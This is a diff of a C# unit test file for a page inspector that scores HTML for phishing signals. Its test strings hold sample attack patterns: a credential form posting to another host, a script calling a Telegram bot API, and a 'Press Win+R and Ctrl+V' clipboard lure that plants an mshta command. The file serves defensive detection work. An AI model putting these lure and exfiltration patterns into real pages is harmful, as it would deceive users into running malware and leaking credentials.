@@ -101,7 +101,7 @@ public sealed class HiddenContentTests
         Assert.Equal(0, PageInspector.Inspect($"<form action='https://garden-api.onrender.com/login'>{Password}</form>", new Uri("https://garden.onrender.com/")).Score);
         Assert.Equal(25, PageInspector.Inspect($"<form action='https://garden-api.pages.dev/login'>{Password}</form>".Replace("pages.dev", "vercel.app", StringComparison.Ordinal), new Uri("https://garden.onrender.com/")).Score);
         Assert.Equal(40, Inspect("<script>fetch('https://api.telegram.org/bot1:a/sendMessage')</script>").Score);
-        Assert.Equal(60, PageInspector.Inspect("<iframe srcdoc=\"Press Win+R &lt;script&gt;navigator.clipboard.writeText('mshta x')&lt;/script&gt;\"></iframe>", new Uri("https://garden.example/")).Score);
+        Assert.Equal(60, PageInspector.Inspect("<iframe srcdoc=\"Press Win+R and Ctrl+V &lt;script&gt;navigator.clipboard.writeText('mshta x')&lt;/script&gt;\"></iframe>", new Uri("https://garden.example/")).Score);
     }
 
     public static TheoryData<string> PagesInAttributesAndNumbers => new()
